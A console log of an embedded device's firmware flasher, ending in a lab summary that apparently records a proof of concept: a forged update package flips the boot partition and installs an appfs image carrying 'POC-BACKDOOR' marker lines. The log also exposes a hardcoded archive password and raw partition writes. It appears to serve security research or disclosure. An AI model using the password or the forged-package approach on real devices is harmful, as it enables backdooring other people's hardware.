+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/atf.bin)
+cat: can't open '/mnt/var/MCU': No such file or directory
+[isp]ISP Power_compare:171 path=/mnt/update/update/ISP/Bin/NUC230/python_v8u0_programming.bin 
+===>>>>POWER_CMP_SIZE=24
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/u-boot.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/Image.bin)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/update/update/ISP/Kernel/rootfs.ramdisk.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/sky/rootfs.rw.ext4.bin.raw)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm -f /mnt/sky/appfs.ext4.emmc.bin.raw)
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (rm /mnt/sky/isp.tar)
+rm: can't remove '/mnt/sky/isp.tar': No such file or directory
+[Thanos]do_system: SUCCESS
+[Thanos]do_system: (sync)
+[Thanos]do_system: SUCCESS
+[Thanos]doisp: 584 remove /mnt/sky/isp.tar done
+[Thanos]do_system: (echo 3 > /proc/sys/vm/drop_caches)
+[Thanos]do_system: SUCCESS
+[Thanos]judge_rootfs_mount 376
+readhand 538 timeout (4)!! [Thanos]judge_rootfs_mount 390 file=aver-boot-part:1, part=1, iPart=1
+[Thanos]doisp: 591 boot_part_cur=1
+[Thanos]do_system: (echo 10 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (4)!! [Thanos]do_system_and_result: rt: /usr/bin/7za
+
+[Thanos]do_system_and_result: SUCCESS
+[Thanos][doisp] 7za enabled
+[Thanos]
+update_raw_partition: 504 updating /mnt/update/update/ISP/Kernel/nvt-evb.bin now...
+
+[Thanos]do_system: (7za x /mnt/update/update/ISP/Kernel/fdt.dat -pAVer3669 -o/mnt/update/update/ISP/Kernel)
+readhand 538 timeout (3)!! [Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: 7-Zip (a) [64] 16.02 : Copyright (c) 1999-2016 Igor Pavlov : 2016-05-21
+
+[Thanos]do_system: rt: p7zip Version 16.02 (locale=C,Utf16=off,HugeFiles=on,64 bits,2 CPUs LE)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Scanning the drive for archives:
+
+[Thanos]do_system: rt: 1 file, 15848 bytes (16 KiB)
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Extracting archive: /mnt/update/update/ISP/Kernel/fdt.dat
+
+[Thanos]do_system: rt: --
+
+[Thanos]do_system: rt: Path = /mnt/update/update/ISP/Kernel/fdt.dat
+
+[Thanos]do_system: rt: Type = zip
+
+[Thanos]do_system: rt: Physical Size = 15848
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Everything is Ok
+
+[Thanos]do_system: rt: 
+
+[Thanos]do_system: rt: Size:       138015
+
+[Thanos]do_system: rt: Compressed: 15848
+
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 512 untar /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]do_system: (rm /mnt/update/update/ISP/Kernel/fdt.dat)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 518 remove /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]do_system: (cat /mnt/update/update/ISP/Kernel/nvt-evb.bin > /dev/mmcblk2p8)
+[Thanos]do_system: SUCCESS
+[Thanos]update_raw_partition: 537 update /mnt/update/update/ISP/Kernel/fdt.dat done
+[Thanos]compare_integrity 225, md5_build=00000000000000000000000000000000
+, result=cfd7a12948388ba4448cea365d750bad size=138015
+[Thanos]update_raw_partition: 547 md5 /dev/mmcblk2p8 fail
+[Thanos][nvt] isp error
+readhand 538 timeout (3)!! [Thanos]do_system: (echo -512 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (2)!! readhand 538 timeout (2)!! readhand 538 timeout (1)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [0]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[Toshiba]toshiba_compare:551, toshiba 115fd36 0
+[Toshiba]prog flash, retry: 10
+[Thanos]do_system: (echo 10 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+[Toshiba]switsh to isp mod
+readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 No such file or directory ===== 
+[isp]cmd: f4, fail (rt : -1)
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [1]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readhand 538 timeout (4)!! readhand 538 timeout (3)!! readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [2]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readhand 538 timeout (4)!! [Thanos]do_system: (echo 20 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (3)!! [Toshiba]toshiba_342_isp:668 write boot
+[Thanos]do_system: (echo 30 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readhand 538 timeout (2)!! readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [3]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [4]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [5]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [6]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [7]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [8]  power51_checksum=0 retry !!!!
+===>>>>POWER_CMP_SIZE=24
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 20, fail (rt : -1)
+[isp]ISP Power_compare:176 power51_checksum=0 
+[isp]ISP Power_compare:180 [9]  power51_checksum=0 retry !!!!
+[isp]Power_compare:193, POWER 2b0391 0
+[isp][power] power_isp:235
+[isp]DeviceSync:839, 
+readn 455 read timeout!! exit!!
+readhand 538 timeout (4)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (3)!! readhand 538 timeout (2)!! readn 455 read timeout!! exit!!
+readhand 538 timeout (1)!! 
+readhand 535 read timeout !!
+
+get_ack 630 Success ===== 
+[isp]cmd: 02, fail (rt : -1)
+[isp][power] Isp Start fail!! exit!!
+[Thanos][power] isp fail!!
+readn 455 read timeout!! exit!!
+[Thanos]do_system: (echo -128 > /mnt/nfs/progress.txt)
+sh: can't create /mnt/nfs/progress.txt: nonexistent directory
+[Thanos]do_system: SUCCESS
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+readn 455 read timeout!! exit!!
+[lab] negative control: flasher still running 60 s after its final line -> killed (the device reboots here)
+
+=== LAB result ===
+[lab] partition.cfg after        : aver-boot-part:1   (flipped by the forged package, untouched by the control)
+[lab] appfs partition p6 md5     : e27e37440d7e20c88f498943db7441f3  -
+[lab]   forged appfs.full.md5    : e27e37440d7e20c88f498943db7441f3
+[lab]   vendor appfs.full.md5    : 2334769bc1a9a8caa243cff78d4db164
+[lab] 'POC-BACKDOOR' marker lines in /dev/mmcblk2p6 : 2
+[lab]   line: POC-BACKDOOR ran as uid=$(id -u) on $(uname -n)
+[lab] p14 kernel  md5 24aa0bf6f96c65f17a3e74bf7135323d  (vendor kernel.md5 24aa0bf6f96c65f17a3e74bf7135323d)
+[lab] p4  ramdisk md5 66c5b68a028c9359b7e429f3f83c2def  (vendor ramdisk.md5 66c5b68a028c9359b7e429f3f83c2def)
+[lab] p5  rootfs  md5 784c9832d3682de47c6d0ee86ee3570a  (vendor rootfs.full.md5 784c9832d3682de47c6d0ee86ee3570a)
+[lab] p8  fdt     md5 cfd7a12948388ba4448cea365d750bad  (vendor fdt.md5 cfd7a12948388ba4448cea365d750bad)
+[lab]    4096 /dev/mmcblk2p1
+[lab]    4096 /dev/mmcblk2p13
+[lab]    2873466 /dev/mmcblk2p14
+[lab]    4096 /dev/mmcblk2p2
+[lab]    4096 /dev/mmcblk2p3
+[lab]    19531543 /dev/mmcblk2p4
+[lab]    167772160 /dev/mmcblk2p5
+[lab]    201326592 /dev/mmcblk2p6
+[lab]    138015 /dev/mmcblk2p8
+[lab] thanos log lines: poc=603 control=270
+=== LAB B07-23 end ===
+[  466.990153] reboot: Power down
